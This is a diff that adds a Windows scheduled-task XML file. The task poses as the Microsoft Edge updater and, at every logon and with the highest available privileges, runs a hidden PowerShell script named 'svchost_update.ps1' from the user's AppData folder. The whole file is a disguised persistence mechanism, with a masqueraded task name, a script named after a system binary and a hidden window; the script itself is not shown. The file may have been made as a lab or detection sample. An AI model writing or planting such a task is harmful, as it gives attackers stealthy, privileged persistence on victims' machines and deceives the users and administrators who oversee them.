@@ -1,0 +1,65 @@
+﻿<?xml version="1.0" encoding="UTF-16"?>
+
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+
+  <RegistrationInfo>
+
+    <URI>\MicrosoftEdgeUpdateTaskMachine</URI>
+
+  </RegistrationInfo>
+
+  <Principals>
+
+    <Principal id="Author">
+
+      <UserId>S-1-5-21-2674548244-918418598-4207701880-1000</UserId>
+
+      <LogonType>InteractiveToken</LogonType>
+
+      <RunLevel>HighestAvailable</RunLevel>
+
+    </Principal>
+
+  </Principals>
+
+  <Settings>
+
+    <DisallowStartIfOnBatteries>true</DisallowStartIfOnBatteries>
+
+    <StopIfGoingOnBatteries>true</StopIfGoingOnBatteries>
+
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+
+    <IdleSettings>
+
+      <Duration>PT10M</Duration>
+
+      <WaitTimeout>PT1H</WaitTimeout>
+
+      <StopOnIdleEnd>true</StopOnIdleEnd>
+
+      <RestartOnIdle>false</RestartOnIdle>
+
+    </IdleSettings>
+
+  </Settings>
+
+  <Triggers>
+
+    <LogonTrigger />
+
+  </Triggers>
+
+  <Actions Context="Author">
+
+    <Exec>
+
+      <Command>powershell.exe</Command>
+
+      <Arguments>-WindowStyle Hidden -File "C:\Users\analyst\AppData\Roaming\Microsoft\Windows\svchost_update.ps1"</Arguments>
+
+    </Exec>
+
+  </Actions>
+
+</Task>
